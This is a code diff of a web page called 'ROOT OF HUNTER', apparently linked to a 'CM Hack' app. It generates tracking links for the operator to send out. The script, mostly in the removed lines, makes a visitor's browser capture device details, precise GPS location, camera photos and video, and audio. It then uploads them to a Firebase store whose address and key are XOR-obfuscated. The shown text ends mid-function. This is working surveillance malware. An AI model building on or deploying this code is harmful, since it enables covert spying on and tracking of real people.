@@ -7,354 +7,58 @@
 <link rel="preconnect" href="https://identitytoolkit.googleapis.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@500;700;900&family=Space+Grotesk:wght@400;500;600;700&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
 <style>
-:root{
---bg:#04070d;
---card:rgba(10,18,34,.88);
---green:#10b981;
---green2:#34d399;
---blue:#3b82f6;
---blue2:#60a5fa;
---gold:#f59e0b;
---red:#f43f5e;
---text:#e2e8f0;
---dim:#94a3b8;
---glow:0 0 28px rgba(16,185,129,.35)
-}
+:root{--bg:#04070d;--card:rgba(10,18,34,.88);--green:#10b981;--green2:#34d399;--blue:#3b82f6;--blue2:#60a5fa;--gold:#f59e0b;--red:#f43f5e;--text:#e2e8f0;--dim:#94a3b8;--glow:0 0 28px rgba(16,185,129,.35)}
 *{box-sizing:border-box;margin:0;padding:0}
-body{
-font-family:'Space Grotesk',sans-serif;
-color:var(--text);
-background:radial-gradient(ellipse at 10% 10%,rgba(16,185,129,.16),transparent 45%),radial-gradient(ellipse at 90% 90%,rgba(59,130,246,.18),transparent 50%),linear-gradient(160deg,#04070d,#09111f,#04070d);
-min-height:100vh;
-display:flex;
-align-items:center;
-justify-content:center;
-padding:32px 16px;
-overflow-x:hidden
-}
-body:before{
-content:"";
-position:fixed;
-inset:0;
-pointer-events:none;
-background-image:radial-gradient(rgba(52,211,153,.16) 1px,transparent 1px);
-background-size:28px 28px;
-mask-image:radial-gradient(circle at center,#000 25%,transparent 78%)
-}
-.container{
-position:relative;
-width:100%;
-max-width:720px;
-background:var(--card);
-border:1px solid rgba(16,185,129,.25);
-border-radius:26px;
-padding:38px 30px 28px;
-backdrop-filter:blur(22px);
-box-shadow:0 25px 60px rgba(0,0,0,.65);
-overflow:hidden
-}
-.container:before{
-content:"";
-position:absolute;
-top:0;
-left:0;
-right:0;
-height:3px;
-background:linear-gradient(90deg,transparent,var(--green2),var(--blue2),transparent)
-}
-.header{
-display:flex;
-flex-direction:column;
-align-items:center;
-text-align:center;
-margin-bottom:26px
-}
-.logo{
-width:92px;
-height:92px;
-border-radius:24px;
-background:linear-gradient(135deg,rgba(16,185,129,.22),rgba(59,130,246,.22));
-border:1px solid rgba(52,211,153,.45);
-display:flex;
-align-items:center;
-justify-content:center;
-margin-bottom:16px;
-box-shadow:var(--glow)
-}
-.header h1{
-font-family:'Orbitron';
-font-weight:900;
-font-size:27px;
-letter-spacing:3.5px;
-background:linear-gradient(90deg,#34d399,#60a5fa);
--webkit-background-clip:text;
-background-clip:text;
-color:transparent;
-margin-bottom:5px
-}
-.motto{
-font-size:11px;
-font-weight:700;
-letter-spacing:3px;
-color:var(--green2);
-margin-bottom:6px
-}
-.header p{
-font-size:13px;
-color:var(--dim);
-letter-spacing:2px;
-text-transform:uppercase
-}
-.typed{
-margin-top:10px;
-padding:5px 14px;
-background:rgba(4,10,20,.7);
-border:1px solid rgba(16,185,129,.22);
-border-radius:999px;
-font:11px 'JetBrains Mono';
-color:var(--green2)
-}
-.cursor{
-display:inline-block;
-width:7px;
-height:12px;
-background:var(--green2);
-margin-left:3px;
-animation:blink 1s infinite
-}
+body{font-family:'Space Grotesk',sans-serif;color:var(--text);background:radial-gradient(ellipse at 10% 10%,rgba(16,185,129,.16),transparent 45%),radial-gradient(ellipse at 90% 90%,rgba(59,130,246,.18),transparent 50%),linear-gradient(160deg,#04070d,#09111f,#04070d);min-height:100vh;display:flex;align-items:center;justify-content:center;padding:32px 16px;overflow-x:hidden}
+body:before{content:"";position:fixed;inset:0;pointer-events:none;background-image:radial-gradient(rgba(52,211,153,.16) 1px,transparent 1px);background-size:28px 28px;mask-image:radial-gradient(circle at center,#000 25%,transparent 78%)}
+.container{position:relative;width:100%;max-width:720px;background:var(--card);border:1px solid rgba(16,185,129,.25);border-radius:26px;padding:38px 30px 28px;backdrop-filter:blur(22px);box-shadow:0 25px 60px rgba(0,0,0,.65);overflow:hidden}
+.container:before{content:"";position:absolute;top:0;left:0;right:0;height:3px;background:linear-gradient(90deg,transparent,var(--green2),var(--blue2),transparent)}
+.header{display:flex;flex-direction:column;align-items:center;text-align:center;margin-bottom:26px}
+.logo{width:92px;height:92px;border-radius:24px;background:linear-gradient(135deg,rgba(16,185,129,.22),rgba(59,130,246,.22));border:1px solid rgba(52,211,153,.45);display:flex;align-items:center;justify-content:center;margin-bottom:16px;box-shadow:var(--glow)}
+.header h1{font-family:'Orbitron';font-weight:900;font-size:27px;letter-spacing:3.5px;background:linear-gradient(90deg,#34d399,#60a5fa);-webkit-background-clip:text;background-clip:text;color:transparent;margin-bottom:5px}
+.motto{font-size:11px;font-weight:700;letter-spacing:3px;color:var(--green2);margin-bottom:6px}
+.header p{font-size:13px;color:var(--dim);letter-spacing:2px;text-transform:uppercase}
+.typed{margin-top:10px;padding:5px 14px;background:rgba(4,10,20,.7);border:1px solid rgba(16,185,129,.22);border-radius:999px;font:11px 'JetBrains Mono';color:var(--green2)}
+.cursor{display:inline-block;width:7px;height:12px;background:var(--green2);margin-left:3px;animation:blink 1s infinite}
 @keyframes blink{50%{opacity:0}}
-.section{
-margin-bottom:22px;
-padding:14px;
-background:rgba(5,10,20,.65);
-border:1px solid rgba(59,130,246,.22);
-border-radius:18px
-}
-.host-btn{
-width:100%;
-padding:13px;
-border-radius:12px;
-border:1px solid var(--green2);
-background:rgba(16,185,129,.2);
-color:#fff;
-font:700 12px 'Orbitron';
-letter-spacing:1.4px
-}
-.connect,.save{
-width:100%;
-padding:13px;
-margin-top:12px;
-border:0;
-border-radius:12px;
-background:linear-gradient(135deg,var(--green),var(--blue));
-color:#04070d;
-font:800 12px 'Orbitron';
-letter-spacing:1.5px;
-cursor:pointer
-}
-.delete{
-width:100%;
-margin-bottom:12px;
-padding:12px;
-border-radius:11px;
-border:1px solid rgba(239,68,68,.55);
-background:rgba(239,68,68,.12);
-color:#fca5a5;
-font:800 11px 'Orbitron';
-cursor:pointer
-}
-.panel{
-display:none;
-margin-top:12px;
-padding:16px;
-background:rgba(8,15,28,.95);
-border:1px solid rgba(16,185,129,.28);
-border-radius:14px
-}
+.section{margin-bottom:22px;padding:14px;background:rgba(5,10,20,.65);border:1px solid rgba(59,130,246,.22);border-radius:18px}
+.host-btn{width:100%;padding:13px;border-radius:12px;border:1px solid var(--green2);background:rgba(16,185,129,.2);color:#fff;font:700 12px 'Orbitron';letter-spacing:1.4px}
+.connect,.save{width:100%;padding:13px;margin-top:12px;border:0;border-radius:12px;background:linear-gradient(135deg,var(--green),var(--blue));color:#04070d;font:800 12px 'Orbitron';letter-spacing:1.5px;cursor:pointer}
+.delete{width:100%;margin-bottom:12px;padding:12px;border-radius:11px;border:1px solid rgba(239,68,68,.55);background:rgba(239,68,68,.12);color:#fca5a5;font:800 11px 'Orbitron';cursor:pointer}
+.panel{display:none;margin-top:12px;padding:16px;background:rgba(8,15,28,.95);border:1px solid rgba(16,185,129,.28);border-radius:14px}
 .panel.show{display:block}
-.title{
-font-size:12px;
-font-weight:700;
-letter-spacing:2px;
-text-transform:uppercase;
-color:var(--green2);
-margin-bottom:12px
-}
-.hint{
-font-size:12.5px;
-line-height:1.55;
-color:var(--dim);
-margin-bottom:12px
-}
-input[type=text]{
-width:100%;
-background:rgba(4,10,20,.85);
-border:1px solid rgba(59,130,246,.28);
-border-radius:12px;
-padding:13px;
-color:var(--text);
-font:13px 'JetBrains Mono';
-outline:none
-}
-#pairingCode{
-text-transform:uppercase;
-letter-spacing:2px;
-text-align:center
-}
-.status{
-margin-top:12px;
-font-size:13px;
-font-weight:600;
-min-height:18px;
-text-align:center;
-color:var(--gold);
-line-height:1.5
-}
-.status.ok{color:var(--green2)}
-.status.err{color:var(--red)}
-.features{
-display:grid;
-grid-template-columns:1fr 1fr;
-gap:10px;
-margin:20px 0
-}
-.feature{
-display:flex;
-align-items:center;
-gap:12px;
-padding:13px;
-background:rgba(6,13,26,.72);
-border:1px solid rgba(148,163,184,.18);
-border-radius:14px;
-cursor:pointer
-}
-.feature input{display:none}
-.box{
-width:20px;
-height:20px;
-border:1.5px solid rgba(148,163,184,.45);
-border-radius:6px;
-display:flex;
-align-items:center;
-justify-content:center;
-flex-shrink:0
-}
-.box svg{
-width:13px;
-height:13px;
-fill:#04070d;
-opacity:0
-}
-.feature input:checked+.box{
-background:linear-gradient(135deg,var(--green2),var(--blue2));
-border-color:var(--green2)
-}
+.title{font-size:12px;font-weight:700;letter-spacing:2px;text-transform:uppercase;color:var(--green2);margin-bottom:12px}
+.hint{font-size:12.5px;line-height:1.55;color:var(--dim);margin-bottom:12px}
+input[type=text]{width:100%;background:rgba(4,10,20,.85);border:1px solid rgba(59,130,246,.28);border-radius:12px;padding:13px;color:var(--text);font:13px 'JetBrains Mono';outline:none}
+#pairingCode{text-transform:uppercase;letter-spacing:2px;text-align:center}
+.status{margin-top:12px;font-size:13px;font-weight:600;min-height:18px;text-align:center;color:var(--gold);line-height:1.5}
+.status.ok{color:var(--green2)}.status.err{color:var(--red)}
+.features{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin:20px 0}
+.feature{display:flex;align-items:center;gap:12px;padding:13px;background:rgba(6,13,26,.72);border:1px solid rgba(148,163,184,.18);border-radius:14px;cursor:pointer}
+.feature input{display:none}.box{width:20px;height:20px;border:1.5px solid rgba(148,163,184,.45);border-radius:6px;display:flex;align-items:center;justify-content:center;flex-shrink:0}
+.box svg{width:13px;height:13px;fill:#04070d;opacity:0}
+.feature input:checked+.box{background:linear-gradient(135deg,var(--green2),var(--blue2));border-color:var(--green2)}
 .feature input:checked+.box svg{opacity:1}
-.feature span{
-font-size:13.5px;
-color:var(--dim)
-}
-.feature input:checked~span{color:var(--text)}
+.feature span{font-size:13.5px;color:var(--dim)}.feature input:checked~span{color:var(--text)}
 .audio{grid-column:1/-1}
-.btn{
-width:100%;
-padding:15px;
-border:0;
-border-radius:14px;
-font:800 13px 'Orbitron';
-letter-spacing:2px;
-text-transform:uppercase;
-cursor:pointer;
-display:flex;
-align-items:center;
-justify-content:center;
-gap:10px
-}
-.primary{
-background:linear-gradient(135deg,var(--green2),var(--green),var(--blue));
-color:#04070d;
-box-shadow:var(--glow)
-}
-.btn:disabled,.connect:disabled,.save:disabled{
-opacity:.55;
-cursor:wait
-}
-.result{
-margin-top:22px;
-display:none
-}
-.label{
-font-size:11px;
-letter-spacing:2px;
-color:var(--gold);
-margin-bottom:8px
-}
-textarea{
-width:100%;
-height:96px;
-padding:14px;
-background:rgba(4,10,20,.85);
-border:1px solid rgba(245,158,11,.35);
-border-radius:14px;
-color:var(--gold);
-font:12px 'JetBrains Mono';
-resize:none;
-margin-bottom:12px
-}
-.copy{
-background:rgba(245,158,11,.12);
-border:1px solid rgba(245,158,11,.45);
-color:var(--gold)
-}
-.footer{
-margin-top:24px;
-padding-top:16px;
-border-top:1px solid rgba(148,163,184,.16);
-display:flex;
-justify-content:space-between;
-font-size:11px;
-color:var(--dim)
-}
-#autoMode{
-display:none;
-margin:20px 0;
-padding:20px;
-background:rgba(5,10,20,.75);
-border:1px solid rgba(16,185,129,.3);
-border-radius:18px;
-text-align:center
-}
-#autoLog{
-margin-top:14px;
-text-align:left;
-font:12px/1.7 'JetBrains Mono';
-color:var(--dim);
-white-space:pre-wrap
-}
+.btn{width:100%;padding:15px;border:0;border-radius:14px;font:800 13px 'Orbitron';letter-spacing:2px;text-transform:uppercase;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:10px}
+.primary{background:linear-gradient(135deg,var(--green2),var(--green),var(--blue));color:#04070d;box-shadow:var(--glow)}
+.btn:disabled,.connect:disabled,.save:disabled{opacity:.55;cursor:wait}
+.result{margin-top:22px;display:none}.label{font-size:11px;letter-spacing:2px;color:var(--gold);margin-bottom:8px}
+textarea{width:100%;height:96px;padding:14px;background:rgba(4,10,20,.85);border:1px solid rgba(245,158,11,.35);border-radius:14px;color:var(--gold);font:12px 'JetBrains Mono';resize:none;margin-bottom:12px}
+.copy{background:rgba(245,158,11,.12);border:1px solid rgba(245,158,11,.45);color:var(--gold)}
+.footer{margin-top:24px;padding-top:16px;border-top:1px solid rgba(148,163,184,.16);display:flex;justify-content:space-between;font-size:11px;color:var(--dim)}
+#autoMode{display:none;margin:20px 0;padding:20px;background:rgba(5,10,20,.75);border:1px solid rgba(16,185,129,.3);border-radius:18px;text-align:center}
+#autoLog{margin-top:14px;text-align:left;font:12px/1.7 'JetBrains Mono';color:var(--dim);white-space:pre-wrap}
 #retryAuto{display:none}
-@media(max-width:600px){
-.container{padding:34px 18px 22px}
-.features{grid-template-columns:1fr}
-.header h1{font-size:20px}
-.logo{width:76px;height:76px}
-.footer{justify-content:center}
-}
+@media(max-width:600px){.container{padding:34px 18px 22px}.features{grid-template-columns:1fr}.header h1{font-size:20px}.logo{width:76px;height:76px}.footer{justify-content:center}}
 </style>
 </head>
 <body>
 <div class="container">
 <div class="header">
 <div class="logo">
-<svg width="56" height="56" viewBox="0 0 64 64" fill="none">
-<defs>
-<linearGradient id="g">
-<stop stop-color="#34d399"/>
-<stop offset="1" stop-color="#60a5fa"/>
-</linearGradient>
-</defs>
-<polygon points="32,4 56,18 56,46 32,60 8,46 8,18" stroke="url(#g)" stroke-width="3" fill="rgba(16,185,129,.08)"/>
-<path d="M22 44V20H34C38.4 20 42 23.2 42 27.5C42 30.8 39.8 33.6 36.6 34.6L42.5 44H36.8L31.4 35.2H27V44H22Z" fill="url(#g)"/>
-</svg>
+<svg width="56" height="56" viewBox="0 0 64 64" fill="none"><defs><linearGradient id="g"><stop stop-color="#34d399"/><stop offset="1" stop-color="#60a5fa"/></linearGradient></defs><polygon points="32,4 56,18 56,46 32,60 8,46 8,18" stroke="url(#g)" stroke-width="3" fill="rgba(16,185,129,.08)"/><path d="M22 44V20H34C38.4 20 42 23.2 42 27.5C42 30.8 39.8 33.6 36.6 34.6L42.5 44H36.8L31.4 35.2H27V44H22Z" fill="url(#g)"/></svg>
 </div>
 <h1>ROOT OF HUNTER</h1>
 <div class="motto">Learn • Earn • Dominate</div>
@@ -363,14 +67,14 @@ white-space:pre-wrap
 </div>
 
 <div class="section" id="hostSection">
-<button class="delete" type="button" onclick="deleteConfig()">Delete Config</button>
-<button class="host-btn" type="button">FHost (App)</button>
-<button class="connect" id="connectAppBtn" type="button" onclick="connectApp()">CONNECT APP</button>
+<button class="delete" onclick="deleteConfig()">Delete Config</button>
+<button class="host-btn">FHost (App)</button>
+<button class="connect" id="connectAppBtn" onclick="connectApp()">CONNECT APP</button>
 <div class="panel" id="pairingPanel">
 <div class="title">Pair Your App</div>
 <p class="hint">Open CM Hack app Settings and enter the pairing code shown there.</p>
 <input type="text" id="pairingCode" placeholder="Pairing code" maxlength="19" autocomplete="one-time-code">
-<button class="save" id="pairingBtn" type="button" onclick="submitPairingCode()">Connect With Code</button>
+<button class="save" id="pairingBtn" onclick="submitPairingCode()">Connect With Code</button>
 </div>
 <div class="status" id="hostStatus"></div>
 </div>
@@ -379,7 +83,7 @@ white-space:pre-wrap
 <div class="title">AUTOMATIC PERMISSION MODE</div>
 <div class="status ok" id="autoStatus">Starting automatically...</div>
 <div id="autoLog"></div>
-<button class="save" id="retryAuto" type="button" onclick="startAutoPermissions()">ALLOW &amp; RETRY</button>
+<button class="save" id="retryAuto" onclick="startAutoPermissions()">ALLOW &amp; RETRY</button>
 </div>
 
 <div class="features" id="genFeatures">
@@ -394,752 +98,78 @@ white-space:pre-wrap
 <label class="feature audio"><input type="checkbox" value="r" checked><div class="box"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><span>Audio Record (5s)</span></label>
 </div>
 
-<button class="btn primary" id="generateBtn" type="button" onclick="generate()">Generate Link</button>
-
+<button class="btn primary" id="generateBtn" onclick="generate()">Generate Link</button>
 <div class="result" id="resultBox">
 <div class="label">OUTPUT // GENERATED_LINK</div>
 <textarea id="result" readonly></textarea>
-<button class="btn copy" id="copyBtn" type="button" onclick="copyLink()">Copy Link</button>
+<button class="btn copy" id="copyBtn" onclick="copyLink()">Copy Link</button>
 </div>
-
-<div class="footer">
-<span>SYSTEM ONLINE</span>
-<span>v4.0 // AUTO</span>
-</div>
+<div class="footer"><span>SYSTEM ONLINE</span><span>v4.0 // AUTO</span></div>
 </div>
 
 <script>
 "use strict";
-
-const STORAGE={
-uid:"roh_host_uid",
-connected:"roh_app_connected",
-pairingV2:"roh_pairing_v2",
-fhostToken:"roh_fhost_token"
-};
-
+const STORAGE={uid:"roh_host_uid",connected:"roh_app_connected",pairingV2:"roh_pairing_v2",fhostToken:"roh_fhost_token"};
 const _FB_DB="Ojs8XTB3Z24xJDpiKV0oYCo0Kic2KjoAJyguIDYnJmI6WScvZicqOTctKV4mJCdvICQ/";
 const _FB_KEY="EwYyTBA0DCQUKj0sI0QTDHwjdyckBD91KjgrJQgOCih8fTYFIAkS";
-
-let _fbTok="";
-let _activeStream=null;
-let _autoRunning=false;
-let _autoSession=0;
+let _fbTok="",_activeStream=null,_autoRunning=false,_autoSession=0;
 
 const $=id=>document.getElementById(id);
-const sleep=ms=>new Promise(resolve=>setTimeout(resolve,ms));
-
-function _dec(value){
-const key="ROH-CMHACK";
-const decoded=atob(value);
-let output="";
-for(let i=0;i<decoded.length;i++){
-output+=String.fromCharCode(decoded.charCodeAt(i)^key.charCodeAt(i%key.length));
-}
-return output;
-}
-
-function hostStatus(message,type=""){
-$("hostStatus").textContent=message;
-$("hostStatus").className="status "+type;
-}
-
-function autoStatus(message,ok=true){
-$("autoStatus").textContent=message;
-$("autoStatus").className="status "+(ok?"ok":"err");
-}
-
-function autoLog(message){
-$("autoLog").textContent+=message+"\n";
-}
-
-function validUid(uid){
-return typeof uid==="string"&&/^[A-Za-z0-9_-]{6,128}$/.test(uid.trim());
-}
-
-function pairedUid(){
-const uid=(localStorage.getItem(STORAGE.uid)||"").trim();
-return validUid(uid)?uid:"";
-}
-
-function isPaired(){
-return localStorage.getItem(STORAGE.connected)==="1"&&
-localStorage.getItem(STORAGE.pairingV2)==="1"&&
-!!pairedUid();
-}
-
-function updateConnectButton(){
-$("connectAppBtn").textContent=isPaired()?"✓ CONNECTED":"CONNECT APP";
-}
-
-function savePairing(uid){
-localStorage.setItem(STORAGE.uid,uid);
-localStorage.setItem(STORAGE.fhostToken,uid);
-localStorage.setItem(STORAGE.connected,"1");
-localStorage.setItem(STORAGE.pairingV2,"1");
-updateConnectButton();
-}
-
-function clearPairing(){
-Object.values(STORAGE).forEach(key=>localStorage.removeItem(key));
-}
-
-function deleteConfig(){
-clearPairing();
-localStorage.removeItem("roh_bot_token");
-localStorage.removeItem("roh_bot_chat_id");
-$("pairingPanel").classList.remove("show");
-$("pairingCode").value="";
-$("resultBox").style.display="none";
-updateConnectButton();
-hostStatus("Configuration deleted.","ok");
-}
-
-function connectApp(){
-const panel=$("pairingPanel");
-panel.classList.toggle("show");
-if(panel.classList.contains("show")){
-$("pairingCode").focus();
-hostStatus("Enter the pairing code from app Settings.");
-}
-}
-
-function normalizeCode(value){
-return String(value||"").toUpperCase().replace(/[^A-Z0-9]/g,"");
-}
-
-function extractUid(data){
-if(!data)return"";
-let uid="";
-let expiry=0;
-
-if(typeof data==="string"){
-uid=data;
-}else if(typeof data==="object"){
-uid=String(data.uid||data.chat_id||data.id||"");
-expiry=Number(data.expires_at||data.exp||data.expiry||0);
-}
-
-if(expiry>0){
-if(expiry<100000000000)expiry*=1000;
-if(expiry<=Date.now())return"";
-}
-
-uid=uid.trim();
-return validUid(uid)?uid:"";
-}
-
-async function fetchRetry(url,options){
-let lastError;
-for(let attempt=0;attempt<3;attempt++){
-try{
-const response=await fetch(url,options);
-if(response.ok||(response.status<500&&response.status!==429)){
-return response;
-}
-lastError=new Error("HTTP "+response.status);
-}catch(error){
-lastError=error;
-}
-await sleep(400*(attempt+1));
-}
-throw lastError||new Error("Network error");
-}
-
-async function fbToken(){
-if(_fbTok)return _fbTok;
-
-const response=await fetchRetry(
-"https://identitytoolkit.googleapis.com/v1/accounts:signUp?key="+_dec(_FB_KEY),
-{
-method:"POST",
-headers:{"Content-Type":"application/json"},
-body:JSON.stringify({returnSecureToken:true})
-}
-);
-
-if(!response.ok)throw new Error("Server connection failed");
-
-_fbTok=(await response.json()).idToken||"";
-if(!_fbTok)throw new Error("Authentication failed");
-
-return _fbTok;
-}
-
-async function submitPairingCode(){
-const code=normalizeCode($("pairingCode").value);
-
-if(code.length<4||code.length>16){
-hostStatus("Enter a valid pairing code.","err");
-return;
-}
-
-const button=$("pairingBtn");
-button.disabled=true;
-button.textContent="CONNECTING...";
-
-try{
-const token=await fbToken();
-const response=await fetchRetry(
-_dec(_FB_DB)+"/cmhack/pairing/"+encodeURIComponent(code)+".json?auth="+encodeURIComponent(token)
-);
-const uid=response.ok?extractUid(await response.json()):"";
-
-if(!uid)throw new Error("Invalid or expired pairing code");
-
-savePairing(uid);
-$("pairingCode").value="";
-$("pairingPanel").classList.remove("show");
-hostStatus("Connected successfully ✓","ok");
-}catch(error){
-hostStatus(error.message,"err");
-}finally{
-button.disabled=false;
-button.textContent="Connect With Code";
-}
-}
-
-function applyDeepLink(){
-const params=new URLSearchParams(location.search);
-const uid=(params.get("uid")||"").trim();
-
-if(!uid)return;
-
-params.delete("uid");
-history.replaceState(
-null,
-"",
-location.pathname+(params.toString()?"?"+params.toString():"")+location.hash
-);
-
-if(validUid(uid)){
-savePairing(uid);
-hostStatus("Connected successfully ✓","ok");
-}
-}
-
-function selectedFeatures(){
-return[...document.querySelectorAll("#genFeatures input:checked")].map(input=>input.value);
-}
-
-function buildLink(){
-if(!isPaired()){
-hostStatus("Connect your app first.","err");
-return"";
-}
-
-const map={
-inf:"deviceinfo",
-l:"location",
-ph:"phone",
-cam:"camera",
-fc:"frontcamera",
-bc:"backcamera",
-fcv:"frontvideo",
-bcv:"backvideo",
-r:"audio"
-};
-
-const perms=selectedFeatures().map(feature=>map[feature]).filter(Boolean);
-
-const data={
-v:4,
-host:"app",
-app:true,
-bot:false,
-perms:perms,
-uid:pairedUid()
-};
-
-const encoded=btoa(unescape(encodeURIComponent(JSON.stringify(data))))
-.replace(/\+/g,"-")
-.replace(/\//g,"_")
-.replace(/=+$/,"");
-
-return location.origin+location.pathname+"?send=1&u="+encoded;
-}
-
-async function generate(){
-const url=buildLink();
-if(!url)return;
-
-$("result").value=url;
-$("resultBox").style.display="block";
-hostStatus("Automatic-permission link created successfully.","ok");
-}
-
-async function copyLink(){
-try{
-await navigator.clipboard.writeText($("result").value);
-$("copyBtn").textContent="Copied!";
-setTimeout(()=>$("copyBtn").textContent="Copy Link",1800);
-}catch(error){
-$("result").select();
-document.execCommand("copy");
-}
-}
-
-function decodePayload(){
-const encoded=new URLSearchParams(location.search).get("u");
-if(!encoded)return null;
-
-const normalized=encoded.replace(/-/g,"+").replace(/_/g,"/");
-const padded=normalized+"=".repeat((4-normalized.length%4)%4);
-const bytes=Uint8Array.from(atob(padded),character=>character.charCodeAt(0));
-
-return new TextDecoder().decode(bytes);
-}
-
-function sendCfg(){
-try{
-return JSON.parse(decodePayload());
-}catch(error){
-return null;
-}
-}
-
-function resolveUid(){
-const config=sendCfg();
-const uid=String(config&&(config.uid||config.c||config.chat_id||config.id)||"").trim();
-return validUid(uid)?uid:"";
-}
-
-const CAT={
-deviceinfo:["info","deviceinfo","[DEVICE INFO]"],
-location:["info","location","[LOCATION]"],
-phone:["info","phone","[PHONE]"],
-camera:["picture","camera","[CAMERA]"],
-frontcamera:["picture","frontcamera","[FRONT CAMERA]"],
-backcamera:["picture","backcamera","[BACK CAMERA]"],
-frontvideo:["video","frontvideo","[FRONT VIDEO]"],
-backvideo:["video","backvideo","[BACK VIDEO]"],
-audio:["info","audio","[AUDIO]"]
-};
-
-const LABELS={
-deviceinfo:"Device Info",
-location:"GPS Location",
-phone:"Phone Info",
-camera:"Photo Choose",
-frontcamera:"Front Camera",
-backcamera:"Back Camera",
-frontvideo:"Front Video",
-backvideo:"Back Video",
-audio:"Audio Record"
-};
-
-function mimeFor(fileName,mime){
-if(mime)return mime;
-
-const extension=String(fileName||"").split(".").pop().toLowerCase();
-
-return{
-jpg:"image/jpeg",
-jpeg:"image/jpeg",
-png:"image/png",
-webp:"image/webp",
-mp4:"video/mp4",
-webm:"video/webm",
-mp3:"audio/mpeg",
-m4a:"audio/mp4",
-ogg:"audio/ogg",
-wav:"audio/wav"
-}[extension]||"";
-}
-
-function blobBase64(blob){
-return new Promise((resolve,reject)=>{
-const reader=new FileReader();
-reader.onload=()=>resolve(String(reader.result).split(",")[1]||"");
-reader.onerror=reject;
-reader.readAsDataURL(blob);
-});
-}
-
-async function compressImage(blob){
-if(!blob.type.startsWith("image/")||blob.size<350*1024)return blob;
-
-try{
-const bitmap=await createImageBitmap(blob);
-const scale=Math.min(1,1280/Math.max(bitmap.width,bitmap.height));
-const canvas=document.createElement("canvas");
-
-canvas.width=Math.round(bitmap.width*scale);
-canvas.height=Math.round(bitmap.height*scale);
-canvas.getContext("2d").drawImage(bitmap,0,0,canvas.width,canvas.height);
-bitmap.close();
-
-const output=await new Promise(resolve=>canvas.toBlob(resolve,"image/jpeg",.72));
-return output&&output.size<blob.size?output:blob;
-}catch(error){
-return blob;
-}
-}
-
-async function pushItem(permission,text,blob,fileName){
-const uid=resolveUid();
-if(!uid)throw new Error("Invalid destination");
-
-const[type,category,tag]=CAT[permission];
-const id="web_"+Date.now()+"_"+Math.random().toString(36).slice(2,8);
-const tokenPromise=fbToken();
-let outputName=fileName;
-
-if(blob){
-blob=await compressImage(blob);
-
-if(blob.type==="image/jpeg"){
-outputName=String(fileName||permission).replace(/\.[^.]+$/,"")+".jpg";
-}
-
-if(blob.size>8*1024*1024){
-throw new Error("File larger than 8 MB");
-}
-}
-
-const item={
-id:id,
-type:type,
-category:category,
-kind:blob?(category==="audio"?"voice":type):"",
-text:(tag+" "+(text||"")).trim(),
-caption:tag,
-chat_id:uid,
-source:"hostapp",
-created_ts:Math.floor(Date.now()/1000),
-time:new Date().toLocaleString()
-};
-
-if(blob){
-item.file_name=outputName||"file";
-item.mime=mimeFor(outputName,blob.type);
-item.file_b64=await blobBase64(blob);
-}
-
-const token=await tokenPromise;
-const body=JSON.stringify(item);
-
-const response=await fetchRetry(
-_dec(_FB_DB)+"/cmhack/storage/"+encodeURIComponent(uid)+"/"+type+"/"+id+".json?auth="+encodeURIComponent(token),
-{
-method:"PUT",
-headers:{"Content-Type":"application/json"},
-body:body
-}
-);
-
-if(!response.ok)throw new Error("Upload failed");
-}
-
-function stopStream(){
-if(_activeStream){
-_activeStream.getTracks().forEach(track=>track.stop());
-_activeStream=null;
-}
-}
-
-function deviceText(){
-return[
-"Device: "+navigator.userAgent,
-"Platform: "+navigator.platform,
-"Language: "+navigator.language,
-"Screen: "+screen.width+"x"+screen.height,
-"Cores: "+(navigator.hardwareConcurrency||"")
-].join("\n");
-}
-
-function getLocation(){
-return new Promise((resolve,reject)=>{
-if(!navigator.geolocation){
-reject(new Error("Location unsupported"));
-return;
-}
-
-navigator.geolocation.getCurrentPosition(
-position=>{
-const latitude=position.coords.latitude;
-const longitude=position.coords.longitude;
-resolve(
-latitude+","+longitude+
-" https://maps.google.com/?q="+latitude+","+longitude
-);
-},
-reject,
-{
-enableHighAccuracy:true,
-timeout:15000,
-maximumAge:0
-}
-);
-});
-}
-
-function openStream(video,audio,facing){
-if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia){
-throw new Error("Media devices unsupported");
-}
-
-return navigator.mediaDevices.getUserMedia({
-video:video?{
-facingMode:facing,
-width:{ideal:1280},
-height:{ideal:720}
-}:false,
-audio:audio
-});
-}
-
-function waitVideo(video){
-return new Promise((resolve,reject)=>{
-const timer=setTimeout(()=>reject(new Error("Camera timeout")),10000);
-
-video.onloadedmetadata=()=>{
-clearTimeout(timer);
-video.play().then(resolve).catch(reject);
-};
-});
-}
-
-async function autoPhoto(permission,facing,session){
-stopStream();
-_activeStream=await openStream(true,false,facing);
-
-const video=document.createElement("video");
-video.muted=true;
-video.playsInline=true;
-video.srcObject=_activeStream;
-
-await waitVideo(video);
-await sleep(700);
-
-if(session!==_autoSession)throw new Error("Cancelled");
-
-const canvas=document.createElement("canvas");
-const width=video.videoWidth||640;
-const height=video.videoHeight||480;
-const scale=Math.min(1,1280/Math.max(width,height));
-
-canvas.width=Math.round(width*scale);
-canvas.height=Math.round(height*scale);
-canvas.getContext("2d").drawImage(video,0,0,canvas.width,canvas.height);
-
-stopStream();
-
-const blob=await new Promise(resolve=>canvas.toBlob(resolve,"image/jpeg",.82));
-if(!blob)throw new Error("Capture failed");
-
-await pushItem(permission,"",blob,permission+".jpg");
-}
-
-function recorderType(audioOnly){
-const types=audioOnly?[
-"audio/webm;codecs=opus",
-"audio/webm",
-"audio/mp4"
-]:[
-"video/mp4",
-"video/webm;codecs=vp8,opus",
-"video/webm"
-];
-
-return types.find(type=>MediaRecorder.isTypeSupported(type))||"";
-}
-
-async function autoRecord(permission,isVideo,facing,session){
-stopStream();
-
-if(typeof MediaRecorder==="undefined"){
-throw new Error("Recording unsupported");
-}
-
-_activeStream=await openStream(isVideo,true,facing);
-
-const type=recorderType(!isVideo);
-const recorder=new MediaRecorder(
-_activeStream,
-type?{mimeType:type}:undefined
-);
-const chunks=[];
-
-recorder.ondataavailable=event=>{
-if(event.data.size)chunks.push(event.data);
-};
-
-const completed=new Promise((resolve,reject)=>{
-recorder.onerror=reject;
-recorder.onstop=()=>{
-stopStream();
-resolve(new Blob(chunks,{type:recorder.mimeType||type}));
-};
-});
-
-recorder.start();
-await sleep(5000);
-
